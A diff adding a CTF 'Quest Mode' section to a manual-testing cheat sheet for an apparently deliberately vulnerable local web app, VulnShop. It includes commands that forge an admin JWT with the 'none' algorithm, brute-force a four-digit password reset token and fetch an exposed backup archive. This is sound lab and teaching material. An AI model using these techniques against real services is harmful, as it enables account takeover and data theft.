@@ -4,6 +4,39 @@ Quick reference for manually testing all 30+ vulnerabilities.
 
 ---
 
+## 0. Quest Mode (CTF)
+
+```bash
+# Quest board with hints
+curl http://127.0.0.1:5000/flags
+
+# Submit a flag
+curl -X POST http://127.0.0.1:5000/api/submit-flag \
+  -H "Content-Type: application/json" \
+  -d '{"player":"your-name","flag":"VULNSHOP{...}"}'
+
+# Standings
+curl http://127.0.0.1:5000/api/leaderboard
+
+# Flag behind forged admin JWT (none alg)
+TOKEN=$(docker exec vulnshop python3 -c \
+  "import jwt; print(jwt.encode({'user':'admin','is_admin':True}, '', algorithm='none'))")
+curl "http://127.0.0.1:5000/api/admin-flag?token=$TOKEN"
+
+# Flag behind 4-digit reset token (brute force)
+for i in $(seq 1000 9999); do
+  curl -s -X POST http://127.0.0.1:5000/api/reset-verify \
+    -H "Content-Type: application/json" \
+    -d "{\"email\":\"admin@vulnshop.local\",\"token\":\"$i\"}" | grep -q '"valid":true' \
+    && echo "FOUND: $i" && break
+done
+
+# Flag in backup.zip
+curl -s http://127.0.0.1:5000/backup.zip -o /tmp/backup.zip && unzip -p /tmp/backup.zip flag.txt
+```
+
+---
+
 ## 1. SQL Injection Endpoints
 
 ### /api/users (GET)
